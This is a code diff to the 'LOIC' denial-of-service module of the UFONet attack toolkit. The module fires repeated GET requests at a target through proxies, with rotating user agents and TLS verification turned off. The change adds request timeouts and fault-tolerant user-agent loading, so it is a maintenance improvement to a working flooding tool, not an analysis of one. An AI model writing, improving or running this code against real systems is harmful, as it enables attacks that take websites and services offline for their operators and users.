@@ -24,7 +24,7 @@ except ImportError:
     urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 # UFONet DoS Web LOIC (Low Orbit Ion Cannon)
-def ionize(self, target, rounds, proxy):
+def ionize(self, target, rounds, proxy, timeout):
     n=0
     try:
         proxyD = { 
@@ -35,7 +35,7 @@ def ionize(self, target, rounds, proxy):
             self.user_agent = random.choice(self.agents).strip()
             headers = {'User-Agent': str(self.user_agent)}
             try:
-                r = requests.get(target, headers=headers, proxies=proxyD, verify=False)
+                r = requests.get(target, headers=headers, proxies=proxyD, verify=False, timeout=timeout)
                 print("[Info] [AI] [LOIC] Firing 'pulse' ["+str(n)+"] -> [HIT!]")
             except Exception:
                 print("[Error] [AI] LOIC: Failed to engage with 'pulse' ["+str(n)+"]")
@@ -46,12 +46,15 @@ class LOIC(object):
     def __init__(self):
         self.agents_file = 'core/txt/user-agents.txt' # set source path to retrieve user-agents
         self.agents = []
-        f = open(self.agents_file)
-        agents = f.readlines()
-        f.close()
-        for agent in agents:
-            self.agents.append(agent)
+        try:
+            with open(self.agents_file) as f:
+                for agent in f.readlines():
+                    self.agents.append(agent)
+        except Exception:
+            pass
+        if not self.agents:
+            self.agents = ['Mozilla/5.0 (UFONet-LOIC)']
 
-    def attacking(self, target, rounds, proxy):
+    def attacking(self, target, rounds, proxy, timeout=5):
         print("[Info] [AI] Low Orbit Ion Cannon (LOIC) is ready to fire: [" , rounds, "pulses ]")
-        ionize(self, target, rounds, proxy) # attack with LOIC using threading
+        ionize(self, target, rounds, proxy, timeout) # attack with LOIC using threading
